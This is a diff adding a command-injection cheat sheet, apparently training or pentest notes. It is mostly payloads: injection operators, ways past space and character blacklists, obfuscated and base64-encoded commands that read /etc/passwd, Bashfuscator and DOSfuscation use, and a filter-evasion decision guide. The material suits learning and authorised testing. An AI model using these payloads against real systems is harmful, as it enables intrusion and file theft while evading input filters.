@@ -1,0 +1,178 @@
+==================================================================
+COMMAND INJECTIONS -- CHEAT SHEET
+Focus: operators, bypass techniques, obfuscation -- Linux & Windows
+==================================================================
+
+
+##################################################################
+# 1. INJECTION OPERATORS
+##################################################################
+
+127.0.0.1; whoami           # Semicolon: runs BOTH commands always (Linux/Mac)
+127.0.0.1 && whoami         # AND: runs second ONLY if first SUCCEEDS
+|| whoami                   # OR: runs second ONLY if first FAILS (leave IP empty)
+127.0.0.1 | whoami          # Pipe: passes output of first to second
+127.0.0.1%0awhoami          # URL-encoded newline -- acts like ; often not filtered
+
+# Windows CMD extra operators:
+127.0.0.1 & whoami          # & always runs both (like ; on Linux)
+127.0.0.1 | whoami          # Pipe works on Windows too
+
+
+##################################################################
+# 2. BYPASSING SPACE FILTERS
+##################################################################
+
+127.0.0.1%09whoami          # Tab (%09) -- treated as whitespace, rarely blacklisted
+127.0.0.1${IFS}whoami       # ${IFS} -- Linux env var whose value IS a space
+{cat,/etc/passwd}           # Brace expansion -- no space needed at all
+127.0.0.1%0awhoami          # Newline separates commands without needing a space
+
+# Windows:
+127.0.0.1%09whoami          # Tab works on Windows too
+
+
+##################################################################
+# 3. BYPASSING BLACKLISTED CHARACTERS (Linux)
+##################################################################
+
+# --- Getting / from environment variables ---
+echo ${PATH:0:1}            # Extracts / (char 0, length 1 of PATH)
+echo ${HOME:0:1}            # Also gives / in most cases
+
+# --- Getting ; from environment variables ---
+echo ${LS_COLORS:10:1}      # Extracts ; (check position with: printenv LS_COLORS)
+
+# --- Getting \ via character shifting ---
+$(tr '!-}' '"~'<<<[)        # Shifts ASCII value of [ by 1 -> \
+
+# --- Full payload with no literal / or space ---
+cat${IFS}${PATH:0:1}etc${PATH:0:1}passwd
+
+
+# --- Windows: extract characters from env vars ---
+echo %HOMEPATH:~6,-11%      # Extracts \ from C:\Users\username -> \
+$env:HOMEPATH[0]            # PowerShell indexing -> \
+$env:TEMP[0]                # Also gives \ usually
+
+
+##################################################################
+# 4. BYPASSING BLACKLISTED COMMANDS
+##################################################################
+
+# Insert characters bash/CMD ignores inside command words:
+
+w'h'o'am'i                  # Single quotes (Linux + Windows) -- must be even count
+w"h"o"am"i                  # Double quotes (Linux + Windows)
+w\ho\am\i                   # Backslash (Linux only)
+who$@ami                    # $@ positional parameter (Linux only) -- expands to nothing
+who^ami                     # ^ escape character (Windows CMD only)
+
+# Mix techniques:
+w'h'o$@a"m"i                # Combining all three Linux tricks -- still executes fine
+
+# Windows -- environment variable substrings:
+set p=whoami && %p%         # Store command in a variable then execute it
+
+
+##################################################################
+# 5. ADVANCED OBFUSCATION (Linux)
+##################################################################
+
+# --- Case manipulation ---
+$(tr '[A-Z]' '[a-z]'<<<'WhOaMi')       # Lowercases at runtime, bypasses case-sensitive filter
+$(a="WhoAmI";printf %s "${a,,}")        # Bash lowercase expansion alternative
+
+# --- Reversed commands ---
+$(rev<<<'imaohw')           # Reverses 'imaohw' back to 'whoami' and executes it
+$(rev<<<'tac')              # Reversed 'cat' -> 'tac' (also a real Linux command)
+
+# --- Base64 encoding ---
+echo -n 'cat /etc/passwd' | base64
+# Output: Y2F0IC9ldGMvcGFzc3dk
+
+bash<<<$(base64${IFS}-d<<<Y2F0IC9ldGMvcGFzc3dk)
+# No spaces, no slashes, no recognisable command words
+
+# --- Hex encoding ---
+echo -n 'cat /etc/passwd' | xxd -p | tr -d '\n'
+# Then: echo -e "\x63\x61\x74\x20\x2f\x65\x74\x63\x2f\x70\x61\x73\x73\x77\x64" | bash
+
+
+##################################################################
+# 6. ADVANCED OBFUSCATION (Windows)
+##################################################################
+
+# Case-insensitive by default:
+WhOaMi                      # CMD and PowerShell don't care about case
+
+# ^ character (CMD escape -- ignored inside words):
+w^h^o^a^m^i
+
+# Environment variable substrings:
+set c=whoami && cmd /c %c%
+
+# PowerShell alternatives:
+iex "whoami"                # Invoke-Expression
+&("whoami")                 # Call operator
+[System.Diagnostics.Process]::Start("whoami")
+
+
+##################################################################
+# 7. STACKING BYPASSES (full example)
+##################################################################
+
+# Target: blocks spaces, blocks /, blocks 'whoami'
+127.0.0.1%0aw'h'o$@am"i"   # Newline + quote bypass + $@ bypass -- no space needed
+
+# Target: blocks spaces, blocks /, needs /etc/passwd
+127.0.0.1%0acat${IFS}${PATH:0:1}etc${PATH:0:1}passwd
+
+# Target: needs base64 to hide everything
+127.0.0.1%0abash<<<$(base64${IFS}-d<<<Y2F0IC9ldGMvcGFzc3dk)
+
+
+##################################################################
+# 8. EVASION TOOLS
+##################################################################
+
+# --- Bashfuscator (Linux) ---
+git clone https://github.com/Bashfuscator/Bashfuscator
+cd Bashfuscator && pip3 install setuptools==65 && python3 setup.py install --user
+./bashfuscator -c 'cat /etc/passwd' -s 1 -t 1 --no-mangling --layers 1
+# -s 1 -t 1 --no-mangling --layers 1 keeps output usable length
+
+# --- DOSfuscation (Windows) ---
+Import-Module .\Invoke-DOSfuscation.ps1
+Invoke-DOSfuscation
+SET COMMAND type C:\Windows\System32\drivers\etc\hosts
+encoding -> 1
+
+
+##################################################################
+# DECISION GUIDE
+##################################################################
+
+Basic injection not working
+  -> Try all operators: ;  &&  ||  |  %0a  &
+
+Output comes back but space is blocked
+  -> %09 (tab), ${IFS}, brace expansion {cmd,arg}
+
+/ or ; is blocked
+  -> ${PATH:0:1} for /, ${LS_COLORS:10:1} for ;
+
+Command word (whoami, cat) is blocked
+  -> Quotes: w'h'o'am'i  |  backslash: w\ho\am\i  |  $@: who$@ami
+
+Nothing recognisable can appear in the payload
+  -> Base64: bash<<<$(base64${IFS}-d<<<BASE64_HERE)
+  -> Reverse: $(rev<<<'imaohw')
+
+All manual attempts fail
+  -> Bashfuscator -s 1 -t 1 --no-mangling --layers 1 (Linux)
+  -> DOSfuscation (Windows)
+
+==================================================================
+END OF CHEAT SHEET
+==================================================================
